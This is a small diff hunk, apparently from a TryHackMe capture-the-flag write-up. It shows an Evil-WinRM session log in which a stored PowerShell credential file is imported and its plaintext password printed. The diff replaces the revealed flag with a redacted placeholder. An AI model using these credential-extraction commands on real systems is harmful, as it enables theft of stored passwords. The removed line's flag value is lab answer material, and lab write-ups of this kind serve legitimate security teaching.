@@ -50,7 +50,7 @@ Progress: 100% : |▓▓▓▓▓▓▓▓▓▒|
 [0;34mInfo: Download successful![0m
 [0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\xyan1d3> $Credential = Import-Clixml -Path "xyan1d3.xml"
 [0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\xyan1d3> $Credential.GetNetworkCredential().password
-LOL here it is -> THM{62ca7e0b901aa8f0b233cade0839b5bb}
+LOL here it is -> THM{REDACTED}
 [0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\xyan1d3> whoami /all
 
 USER INFORMATION
